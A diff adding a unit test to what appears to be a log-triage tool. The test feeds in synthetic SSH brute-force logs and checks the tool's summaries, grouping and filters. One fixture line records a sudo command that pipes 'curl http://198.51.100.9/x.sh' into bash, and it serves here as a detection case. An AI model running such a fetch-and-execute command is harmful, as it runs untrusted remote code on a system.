@@ -848,6 +848,31 @@ test('short answer: break-in, harmless noise, nothing found, unreadable', () => 
   assert.notEqual(tries.level, 'high', 'failed guesses alone are not a break-in');
 });
 
+import { groupFindings } from '../js/plain.js';
+import { filterFindings as findingsMatching } from '../js/query.js';
+test('short answer: password guessing that never worked says so, and nothing else hides behind it', () => {
+  const at = (h, m, s) => `2026-11-30T${String(h).padStart(2, '0')}:${String(m).padStart(2, '0')}:${String(s).padStart(2, '0')}Z web-01 `;
+  const guesses = Array.from({ length: 6 }, (_, a) => Array.from({ length: 8 }, (_, i) => at(a, i, 0) + `sshd[1]: Failed password for root from 203.0.113.${a + 1} port 4000 ssh2`)).flat();
+  const dana = at(9, 0, 0) + 'sshd[1]: Accepted publickey for dana from 192.0.2.10 port 4000 ssh2';
+  const run = (...more) => { const p = parseLogs([...guesses, ...more].join('\n')), findings = runRules(p.events, DEFAULTS); return { ...p, name: 'Untitled case', findings, verdicts: {}, storylines: buildStorylines(findings, p.events, DEFAULTS) }; };
+  const c = run(dana), a = shortAnswer(c);
+  assert.equal(a.title, 'Password guessing, but no sign it worked'); assert.equal(a.level, 'medium');
+  assert.match(a.text, /^6 addresses failed to log in 48 times, and these logs don't show any of them getting in\./);
+  assert.match(a.next[0], /Turn off password logins for SSH on web-01/); assert.match(a.next.at(-1), /dana from 192\.0\.2\.10\.$/);
+  assert.ok(c.findings.some(f => f.id === a.focus));
+  assert.match(shortAnswer(run()).next.at(-1), /if you can/, 'nobody logged in, so there is nobody to check');
+  const other = c => assert.doesNotMatch(shortAnswer(c).title, /no sign it worked/);
+  other(run(at(20, 0, 0) + 'sshd[1]: Accepted password for bob from 203.0.113.3 port 4000 ssh2')); // a guesser got in, hours later
+  other(run(...Array.from({ length: 8 }, (_, i) => at(12, i, 0) + 'sshd[1]: Failed password for root from 10.0.0.9 port 4000 ssh2'))); // one is inside
+  other(run(at(13, 0, 0) + 'sudo: dana : TTY=pts/0 ; PWD=/ ; USER=root ; COMMAND=/usr/bin/curl http://198.51.100.9/x.sh | bash')); // something else is serious
+
+  const groups = groupFindings(c.findings);
+  assert.deepEqual(groups.map(g => [g.title, g.findings.length]), [['Password guessing: 6 addresses', 6]]);
+  assert.equal(findingsMatching(c.findings, {}, 'all', 'rule:=brute-force').length, 6); assert.equal(findingsMatching(c.findings, {}, 'all', 'rule:=spray').length, 0);
+  assert.match(toMessage(c), /What was flagged[^]*- Password guessing: 6 addresses\n\nDo this first/);
+  const few = c.findings.slice(0, 3); assert.deepEqual(groupFindings(few).map(g => g.title), few.map(f => f.title));
+});
+
 test('unread logs say what to add instead, but only when it is clear', () => {
   const next = text => { const p = parseLogs(text); assert.equal(p.events.length, 0, text); return shortAnswer({ ...p, findings: [], storylines: [] }).next[0]; };
   assert.match(next('Level,Date and Time,Source,Event ID,Task Category\nInformation,12/14/2026 2:00:00 AM,Security,4624,Logon'), /choose XML/);
